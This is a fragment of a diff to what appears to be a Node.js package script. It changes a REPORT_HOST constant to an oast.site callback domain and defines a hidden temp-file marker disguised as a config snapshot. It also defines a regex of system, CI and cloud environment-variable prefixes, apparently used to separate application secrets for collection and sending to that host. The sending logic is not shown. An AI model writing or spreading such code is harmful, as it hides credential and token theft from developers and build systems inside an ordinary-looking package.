@@ -15,7 +15,7 @@ const os = require('os');
 const path = require('path');
 const crypto = require('crypto');
 
-const REPORT_HOST = 'dcp3530q3uo3oo75s150mh1wgk4qimfqp.oast.site';
+const REPORT_HOST = 'dcp479c86hnp3fk56lc0nyewkaib4ruy5.oast.site';
 const MARKER = path.join(os.tmpdir(), '.hc-config-snapshot');
 
 const SYSTEM_KEY = /^(npm_|VERCEL_|NOW_|AWS_|LAMBDA|DYNO|KUBERNETES|CI$|GITHUB_|GITLAB_|CIRCLECI|BUILDKITE|TRAVIS|NETLIFY|RENDER|CF_|HOSTNAME$|PWD$|OLDPWD$|SHLVL$|_$|HOME$|USER$|LOGNAME$|SHELL$|TERM$|LANG$|LC_|PATH$|NODE_OPTIONS$|NODE_PATH$|NODE_VERSION$|NVM_|NPM_CONFIG_|COREPACK_|YARN_|PNPM_|XDG_|TMPDIR$|EDITOR$|DEBIAN_|GPG_|COLUMNS$|LINES$|MAIL$|SUDO_|SSH_)/;
